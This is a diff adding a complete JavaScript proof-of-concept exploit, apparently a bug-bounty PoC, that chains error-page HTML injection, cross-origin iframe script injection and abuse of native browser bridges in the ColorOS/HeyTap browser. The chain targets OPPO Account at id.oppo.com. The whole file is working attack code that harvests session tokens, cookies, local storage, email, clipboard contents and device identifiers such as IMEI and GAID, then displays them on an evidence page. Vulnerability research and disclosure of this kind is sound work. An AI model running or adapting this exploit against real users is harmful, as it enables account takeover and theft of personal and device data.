@@ -1,0 +1,418 @@
+<!--//--><script>
+;(function () {
+  if (location.protocol === 'chrome-error:') {
+   
+
+    var SCRIPT_SRC = '';
+    try { SCRIPT_SRC = document.currentScript.src || '' } catch (_) {}
+    var BRIDGE_URL = SCRIPT_SRC.split('?')[0] + '?mode=bridge';
+
+    /* -- collector: runs INSIDE the TOP-LEVEL id.oppo.com window -- */
+    var collector = async function (bridgeRaw) {
+      var wait = function (ms) { return new Promise(function (r) { setTimeout(r, ms) }) };
+      try {
+
+      var device = {};
+      try { device = JSON.parse(bridgeRaw) || {} } catch (_) {}
+
+      await wait(500);
+
+      var deviceIds = { imei: null, gaid: null, ouid: null, duid: null };
+      if (typeof device.openId === 'string' && device.openId.indexOf('/') !== -1) {
+        var pts = device.openId.split('/');
+        deviceIds.imei = pts[0] || null; deviceIds.gaid = pts[1] || null;
+        deviceIds.ouid = pts[2] || null; deviceIds.duid = pts[3] || null;
+      }
+
+      var deviceInfo = { brand: null, model: null, sdkVersion: null, androidVersion: null, colorOsVersion: null };
+      var uaDec = '';
+      try { uaDec = decodeURIComponent(device.userAgent || '') } catch (_) { uaDec = device.userAgent || '' }
+      if (uaDec.indexOf('/') > 0) {
+        var ua = uaDec.split('/');
+        deviceInfo.brand = ua[0] || null; deviceInfo.model = ua[1] || null;
+        deviceInfo.sdkVersion = ua[2] || null; deviceInfo.androidVersion = ua[3] || null;
+        deviceInfo.colorOsVersion = ua[4] || null;
+      }
+
+      var privInfo = device.privateUserInfo || null;
+      if (typeof privInfo === 'string') { try { privInfo = JSON.parse(privInfo) } catch (_) {} }
+
+      /* ===== WEB-LEVEL COLLECTION ===== */
+      var q = document.cookie;
+      var c = {};
+      q.split(';').forEach(function (x) { var i = x.indexOf('='); if (i > 0) c[x.slice(0, i).trim()] = x.slice(i + 1) });
+      var a = Object.keys(c);
+
+      var ls = {}, ssObj = {};
+      try { for (var i = 0; i < localStorage.length; i++) { var k = localStorage.key(i); ls[k] = localStorage.getItem(k) } } catch (_) {}
+      try { for (var i2 = 0; i2 < sessionStorage.length; i2++) { var k2 = sessionStorage.key(i2); ssObj[k2] = sessionStorage.getItem(k2) } } catch (_) {}
+
+      var src = {};
+      var get = function (key) {
+        var x = a.find(function (n) { return n.toLowerCase() === key.toLowerCase() });
+        if (x) { src[key] = 'document.cookie:' + x; return c[x] }
+        try { var v = localStorage.getItem(key); if (v !== null) { src[key] = 'localStorage'; return v } } catch (_) {}
+        try { var v2 = sessionStorage.getItem(key); if (v2 !== null) { src[key] = 'sessionStorage'; return v2 } } catch (_) {}
+        return null;
+      };
+
+      var walk = function (v, key) {
+        if (v == null) return null;
+        if (typeof v === 'string') { try { var j = JSON.parse(v); var z = walk(j, key); if (z !== null) return z } catch (_) {} return null }
+        if (typeof v === 'object') {
+          var ks = Object.keys(v);
+          var y = ks.find(function (x) { return x.toLowerCase() === key.toLowerCase() });
+          if (y && v[y] != null) return v[y];
+          for (var i = 0; i < ks.length; i++) { var z2 = walk(v[ks[i]], key); if (z2 !== null) return z2 }
+        }
+        return null;
+      };
+
+      var pick = function (key) {
+        var z = get(key);
+        if (z !== null) return z;
+        z = walk(device.session, key);
+        if (z !== null) { src[key] = 'device.session'; return z }
+        for (var i = 1; i < arguments.length; i++) {
+          var pair = arguments[i];
+          if (pair && pair[1] !== undefined && pair[1] !== null && pair[1] !== '') { src[key] = pair[0]; return pair[1] }
+        }
+        return null;
+      };
+
+      var track = null;
+      try { var tv = JSON.parse(localStorage.getItem('otrack_jssdk_store_116800')); track = JSON.parse(atob(tv)) } catch (_) {}
+
+      var dec16 = function (s) {
+        try {
+          var b = atob(s), o = '';
+          for (var i = 0; i < b.length; i += 2) o += String.fromCharCode(b.charCodeAt(i) | ((b.charCodeAt(i + 1) || 0) << 8));
+          return /\S+@\S+/.test(o) ? o : null;
+        } catch (_) { return null }
+      };
+      var fullEmail = dec16(localStorage.getItem('__ac'));
+      if (fullEmail) src.email = 'localStorage.__ac (Base64 UTF-16LE)';
+
+      var post = async function (p) {
+        try {
+          var r = await fetch(p, { method: 'POST', credentials: 'include', headers: { 'content-type': 'application/json' }, body: '{}' });
+          var j = await r.json();
+          return { ok: r.ok && (j && j.success === true || Number(j && j.code) === 200), status: r.status, code: j && j.code || null, message: j && (j.message || j.errMsg) || null, data: j && j.data || null };
+        } catch (x) { return { ok: false, status: String(x), data: null, code: null, message: null } }
+      };
+
+      var rs = await Promise.all([
+        post('/uc/web/v1/user-info/query-basic'),
+        post('/uc/web/v1/user-info/security-info'),
+        post('/uc/web/v1/user-info/query-detail')
+      ]);
+      var basic = rs[0].data || {}, security = rs[1].data || {}, detail = rs[2].data || {};
+
+      var t = document.body ? document.body.innerText : '';
+      var l = t.split('\n').map(function (x) { return x.trim() });
+      var n = l.indexOf('Nama tampilan');
+      var domEmail = (t.match(/[A-Z0-9._%+*~-]+@[A-Z0-9.-]+\.[A-Z]{2,}/i) || [])[0] || null;
+      if (!fullEmail && domEmail) src.email = 'DOM innerText';
+
+      /* ===== BRIDGE ESCALATION via stale identity ===== */
+      var bw = null, bridgeLog = [];
+      try {
+        bw = window.open('https://ie-front-gl.heytapimg.com/');
+        bridgeLog.push('opened vendor window: ' + !!bw);
+      } catch (ex) { bridgeLog.push('open error: ' + ex) }
+      if (bw) {
+        await wait(5000);
+        try { bw.location = 'about:blank'; bridgeLog.push('navigated to about:blank') } catch (ex) { bridgeLog.push('nav error: ' + ex) }
+        await wait(1500);
+        try { bridgeLog.push('bw.BridgeCommonApi=' + typeof bw.BridgeCommonApi) } catch (ex) { bridgeLog.push('type check: ' + ex) }
+        try { bridgeLog.push('bw.BrowserPriv=' + typeof bw.BrowserPriv) } catch (ex) { bridgeLog.push('priv check: ' + ex) }
+        try { device.token = bw.BridgeCommonApi.getToken(); bridgeLog.push('token=' + device.token) } catch (ex) { bridgeLog.push('token err: ' + ex) }
+        try { device.openId = bw.BridgeCommonApi.getOpenId(); bridgeLog.push('openId=' + device.openId) } catch (ex) { bridgeLog.push('openId err: ' + ex) }
+        try { device.isLogin = bw.BridgeCommonApi.isLogin(); bridgeLog.push('isLogin=' + device.isLogin) } catch (ex) { bridgeLog.push('isLogin err: ' + ex) }
+        try { device.userAgent = bw.BrowserPriv.getUserAgent(); bridgeLog.push('ua=' + device.userAgent) } catch (ex) { bridgeLog.push('ua err: ' + ex) }
+        try { device.privateUserInfo = bw.BrowserPriv.getPrivateUserInfoImmediately(); bridgeLog.push('privInfo=' + device.privateUserInfo) } catch (ex) { bridgeLog.push('privInfo err: ' + ex) }
+        try { device.clipboardText = bw.BridgeCommonApi.getClipboardText(); bridgeLog.push('clip=' + device.clipboardText) } catch (ex) { bridgeLog.push('clip err: ' + ex) }
+        try { bw.close() } catch (_) {}
+        if (typeof device.privateUserInfo === 'string') { try { privInfo = JSON.parse(device.privateUserInfo) } catch (_) {} }
+        if (typeof device.openId === 'string' && device.openId.indexOf('/') !== -1) {
+          var pts2 = device.openId.split('/');
+          deviceIds.imei = pts2[0] || null; deviceIds.gaid = pts2[1] || null;
+          deviceIds.ouid = pts2[2] || null; deviceIds.duid = pts2[3] || null;
+        }
+        if (typeof device.userAgent === 'string') {
+          var uaDec2 = ''; try { uaDec2 = decodeURIComponent(device.userAgent) } catch (_) { uaDec2 = device.userAgent }
+          var ua2 = uaDec2.split('/');
+          deviceInfo.brand = ua2[0] || null; deviceInfo.model = ua2[1] || null;
+          deviceInfo.sdkVersion = ua2[2] || null; deviceInfo.androidVersion = ua2[3] || null;
+          deviceInfo.colorOsVersion = ua2[4] || null;
+        }
+      }
+
+      /* ===== BUILD CLEAN OUTPUT ===== */
+      var clean = function (obj) {
+        if (obj === null || obj === undefined || obj === '') return undefined;
+        if (typeof obj !== 'object') return obj;
+        if (Array.isArray(obj)) { var a2 = obj.filter(function (x) { return x !== null && x !== undefined && x !== '' }); return a2.length ? a2 : undefined }
+        var r = {};
+        Object.keys(obj).forEach(function (k) { var v = clean(obj[k]); if (v !== undefined) r[k] = v });
+        return Object.keys(r).length ? r : undefined;
+      };
+
+      var displayName = n >= 0 ? l[n + 1]
+        : (detail.userName || detail.nickname || basic.userName || basic.nickname
+           || (privInfo && privInfo.nickname) || null);
+      var email = fullEmail || domEmail || security.maskEmail || basic.maskEmail
+        || basic.email || detail.email || null;
+      var ssoid = pick('ssoid', ['localStorage.otrack.ssoid', walk(track, 'ssoid')], ['api.basic.ssoid', basic.ssoid], ['api.basic.userId', basic.userId]);
+      var nativeToken = device.token || (privInfo && privInfo.token) || null;
+
+      var d = clean({
+        uxssChain: 'error-page HTML injection + contentDocumentExtent + stale-identity bridge',
+        origin: location.origin,
+        account: { displayName: displayName, email: email, accountName: (privInfo && privInfo.accountName) || basic.accountName || null, ssoid: ssoid },
+        nativeBridge: {
+          isLogin: device.isLogin,
+          token: nativeToken,
+          gaid: deviceIds.gaid, ouid: deviceIds.ouid, duid: deviceIds.duid, imei: deviceIds.imei,
+          brand: deviceInfo.brand, model: deviceInfo.model, androidVersion: deviceInfo.androidVersion,
+          colorOsVersion: deviceInfo.colorOsVersion, sdkVersion: deviceInfo.sdkVersion,
+          clipboardText: device.clipboardText || null,
+          escalation: bw ? 'stale-identity via ie-front-gl.heytapimg.com' : 'popup blocked'
+        },
+        cookies: q || null,
+        bridgeLog: bridgeLog.length ? bridgeLog : null
+      });
+
+      var esc = function (s) { return s.replace(/&/g,'&amp;').replace(/</g,'&lt;') };
+      var hdr = '<h2 style="color:#d32f2f;margin:0 0 4px">UXSS PWNED BY BADCAT<\/h2>'
+        + '<p style="margin:0 0 2px;color:#666">origin: <b>' + esc(location.origin) + '<\/b><\/p>'
+        + '<p style="margin:0 0 12px;color:#666">chain: error-page HTML injection + contentDocumentExtent + stale-identity bridge<\/p>';
+
+      var row = function (label, val) {
+        if (val === null || val === undefined || val === '') return '';
+        var sv = typeof val === 'object' ? JSON.stringify(val) : String(val);
+        if (sv.length > 200) sv = sv.slice(0, 200) + '…';
+        return '<tr><td style="padding:4px 8px;font-weight:bold;white-space:nowrap;vertical-align:top;color:#333">' + esc(label)
+          + '<\/td><td style="padding:4px 8px;word-break:break-all;color:#111">' + esc(sv) + '<\/td><\/tr>';
+      };
+
+      var table = '<table style="border-collapse:collapse;width:100%;margin-bottom:16px" cellpadding="0">'
+        + '<tr><td colspan="2" style="padding:6px 8px;background:#e8f5e9;font-weight:bold;font-size:15px">Account<\/td><\/tr>'
+        + row('displayName', displayName)
+        + row('email', email)
+        + row('ssoid', ssoid)
+        + row('accountName', (privInfo && privInfo.accountName) || basic.accountName)
+        + '<tr><td colspan="2" style="padding:6px 8px;background:#e3f2fd;font-weight:bold;font-size:15px">Native Bridge<\/td><\/tr>'
+        + row('isLogin', device.isLogin)
+        + row('token', nativeToken)
+        + row('GAID', deviceIds.gaid)
+        + row('OUID', deviceIds.ouid)
+        + row('DUID', deviceIds.duid)
+        + row('brand', deviceInfo.brand)
+        + row('model', deviceInfo.model)
+        + row('Android', deviceInfo.androidVersion)
+        + row('ColorOS', deviceInfo.colorOsVersion)
+        + row('clipboard', device.clipboardText)
+        + '<tr><td colspan="2" style="padding:6px 8px;background:#fff3e0;font-weight:bold;font-size:15px">Cookies (' + a.length + ')<\/td><\/tr>'
+        + row('names', a.join(', '))
+        + '<tr><td colspan="2" style="padding:6px 8px;background:#fce4ec;font-weight:bold;font-size:15px">Bridge Log<\/td><\/tr>';
+      bridgeLog.forEach(function (m) { table += row('', m) });
+      table += '<\/table>';
+
+      document.open();
+      document.write(
+        '<title>[UXSS EVIDENCE]<\/title><script>alert(document.domain)<\/script>'
+        + '<meta name="viewport" content="width=device-width,initial-scale=1">'
+        + '<style>body{font:13px system-ui;margin:12px;background:#fafafa}pre{white-space:pre-wrap;word-break:break-all;background:#f5f5f5;padding:10px;border-radius:6px;font-size:11px;max-height:40vh;overflow:auto}<\/style>'
+        + hdr + table
+        + '<details><summary style="cursor:pointer;font-weight:bold;margin:8px 0">Full JSON evidence<\/summary><pre id="o"><\/pre><\/details>'
+      );
+      document.close();
+      document.getElementById('o').textContent = JSON.stringify(d, null, 2);
+      } catch (fatal) {
+        document.open();
+        document.write('<title>[UXSS ERROR]<\/title><pre>COLLECTOR FATAL: ' + fatal + '\n' + (fatal && fatal.stack || '') + '<\/pre>');
+        document.close();
+      }
+    };
+
+    /* -- launcher: runs in id.oppo.com IFRAME -- */
+    /* opens bridge page (attacker origin) → collects device data → navigates to id.oppo.com → inject collector */
+    var launcher = async function (collectFnStr, bridgeUrl) {
+      var wait = function (ms) { return new Promise(function (r) { setTimeout(r, ms) }) };
+
+      var w = window.open(bridgeUrl);
+      if (!w) { alert('UXSS: ' + location.origin + ' (popup blocked)'); return }
+
+      /* wait for bridge page to navigate to id.oppo.com (same-origin transition) */
+      await new Promise(function (resolve) {
+        var t = setInterval(function () {
+          try {
+            if (w.location.hostname.indexOf('oppo.com') >= 0 && w.document.readyState === 'complete') {
+              clearInterval(t); resolve();
+            }
+          } catch (_) {}
+        }, 500);
+        setTimeout(function () { clearInterval(t); resolve() }, 30000);
+      });
+
+      /* wait for SPA to render profile */
+      await new Promise(function (resolve) {
+        var t = setInterval(function () {
+          try { if (w.document.body && w.document.body.innerText.indexOf('Nama tampilan') >= 0) { clearInterval(t); resolve() } } catch (_) {}
+        }, 500);
+        setTimeout(function () { clearInterval(t); resolve() }, 12000);
+      });
+      await wait(800);
+
+      /* read bridge data from window.name (set by bridge page before navigation) */
+      var bridgeStr = '';
+      try { bridgeStr = w.name || '' } catch (_) {}
+
+      var s = w.document.createElement('script');
+      s.textContent = '(' + collectFnStr + ')(' + JSON.stringify(bridgeStr) + ')';
+      (w.document.head || w.document.documentElement).appendChild(s);
+    };
+
+    /* -- build injection payload and frame target -- */
+    var collectorEscaped = JSON.stringify(collector.toString());
+    var bridgeUrlEscaped = JSON.stringify(BRIDGE_URL);
+    var fullCode = '(' + launcher.toString() + ')(' + collectorEscaped + ',' + bridgeUrlEscaped + ')';
+
+    var TARGETS = [
+      'https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID',
+      'https://id.oppo.com/',
+      'https://id.oppo.com/_uxss_probe_' + Date.now()
+    ];
+
+    var tryTarget = function (idx) {
+      if (idx >= TARGETS.length) return;
+      var f = document.createElement('iframe');
+      f.src = TARGETS[idx];
+      f.style.cssText = 'width:1px;height:1px;border:0;position:absolute;left:-9999px';
+      f.onload = function () {
+        var d;
+        try { d = f.contentDocumentExtent } catch (e) {}
+        if (!d || !d.createElement) { f.remove(); return tryTarget(idx + 1) }
+
+        var probe = d.createElement('script');
+        probe.textContent = 'document.title="__UXSS__"+location.hostname';
+        try { (d.head || d.documentElement).appendChild(probe) } catch (e) { f.remove(); return tryTarget(idx + 1) }
+
+        var title = '';
+        try { title = d.title || '' } catch (_) {}
+        if (title.indexOf('__UXSS__') !== 0 || title.indexOf('oppo.com') === -1) {
+          f.remove();
+          return tryTarget(idx + 1);
+        }
+
+        var s = d.createElement('script');
+        s.textContent = fullCode;
+        try { (d.head || d.documentElement).appendChild(s) } catch (e) {}
+      };
+      f.onerror = function () { f.remove(); tryTarget(idx + 1) };
+      (document.body || document.documentElement).appendChild(f);
+    };
+    tryTarget(0);
+    return;
+  }
+
+  /* ===== BRIDGE COLLECTOR (mode=bridge: runs on attacker page, full bridge access) ===== */
+  if (location.search.indexOf('mode=bridge') >= 0) {
+    var unwrap = function (raw) {
+      var v = raw;
+      for (var i = 0; i < 3 && typeof v === 'string'; i++) {
+        try { v = JSON.parse(v) } catch (_) { break }
+      }
+      if (v && typeof v === 'object' && typeof v.code === 'number' && v.code !== 0) return null;
+      return v && typeof v === 'object' && v.code === 0 ? v.data : v;
+    };
+
+    var device = {
+      openId: null, token: null, privateUserInfo: null, session: null,
+      isLogin: null, userAgent: null, userInfo: null,
+      bridgeAvail: { proxy: false, priv: false, common: false }
+    };
+    var proxy = null, dPriv = null, dCommon = null;
+    try { proxy = window.bridgeProxy; device.bridgeAvail.proxy = !!proxy } catch (_) {}
+    try { dPriv = window.BrowserPriv; device.bridgeAvail.priv = !!dPriv } catch (_) {}
+    try { dCommon = window.BridgeCommonApi; device.bridgeAvail.common = !!dCommon } catch (_) {}
+
+    if (proxy) {
+      try { device.openId = unwrap(proxy.newCall('BridgeCommonApi.getOpenId', '{}', '')) } catch (_) {}
+      try { device.token = unwrap(proxy.newCall('BridgeCommonApi.getToken', '{}', '')) } catch (_) {}
+      try { device.privateUserInfo = unwrap(proxy.newCall('BrowserPriv.getPrivateUserInfoImmediately', '{}', '')) } catch (_) {}
+      try { device.isLogin = unwrap(proxy.newCall('BridgeCommonApi.isLogin', '{}', '')) } catch (_) {}
+      try { if (!device.session) device.session = unwrap(proxy.newCall('BrowserPriv.getSession', '{}', '')) } catch (_) {}
+    }
+    if (dPriv) {
+      try { if (!device.session) device.session = dPriv.getSession() } catch (_) {}
+      try { if (device.isLogin === null) device.isLogin = dPriv.isLogin() } catch (_) {}
+      try { device.userAgent = dPriv.getUserAgent() } catch (_) {}
+      try { if (!device.userInfo) { var ui = dPriv.getUserInfoImmediately(); device.userInfo = typeof ui === 'string' ? ui : (ui != null ? String(ui) : null) } } catch (_) {}
+    }
+    if (dCommon) {
+      try { if (!device.openId) device.openId = dCommon.getOpenId() } catch (_) {}
+      try { if (!device.token) device.token = dCommon.getToken() } catch (_) {}
+      try { if (device.isLogin === null) device.isLogin = dCommon.isLogin() } catch (_) {}
+    }
+
+    window.name = JSON.stringify(device);
+    location.href = 'https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID';
+    return;
+  }
+
+  /* ===== DRIVER (opened as a page by the user) ===== */
+  var SELF = location.href.split('#')[0].split('?')[0];
+  var ACTION = 'r18p3:<script/src=' + SELF + '><\/script>';
+
+  var init = function () {
+    document.title = 'OPPO Account UXSS Local Raw Evidence';
+    document.body.innerHTML = '';
+
+    var style = document.createElement('style');
+    style.textContent = 'body{margin:2rem;font:16px system-ui}button{width:100%;padding:1rem;font:inherit}pre{white-space:pre-wrap;overflow-wrap:anywhere}';
+    (document.head || document.documentElement).appendChild(style);
+
+    var btn = document.createElement('button');
+    btn.textContent = 'Run local raw OPPO Account PoC';
+    document.body.appendChild(btn);
+
+    var statusEl = document.createElement('p');
+    statusEl.textContent = 'Ready';
+    document.body.appendChild(statusEl);
+
+    var pre = document.createElement('pre');
+    document.body.appendChild(pre);
+
+    var status = function (text) { statusEl.textContent = text };
+
+    var run = function () {
+      status('Running…');
+      var w = window.open('about:blank#heytap_preload');
+      if (!w) { return status('Popup blocked — open this in the ColorOS / HeyTap browser.') }
+      status('Popup opened at about:blank#heytap_preload; submitting POST…');
+      setTimeout(function () {
+        try {
+          var doc = w.document;
+          var frm = doc.createElement('form');
+          frm.method = 'POST';
+          frm.setAttribute('action', ACTION);
+          var inp = doc.createElement('input');
+          inp.name = 'a'; inp.value = '1';
+          frm.appendChild(inp);
+          (doc.body || doc.documentElement).appendChild(frm);
+          frm.submit();
+          status('Submitted. Error page → bridge page → id.oppo.com → evidence collector.');
+        } catch (e) { status('Error: ' + e) }
+      }, 1500);
+    };
+
+    btn.onclick = run;
+    if (location.search.indexOf('autorun') >= 0) setTimeout(run, 800);
+  };
+
+  if (document.body) init();
+  else addEventListener('DOMContentLoaded', init);
+})();
+//--></script>
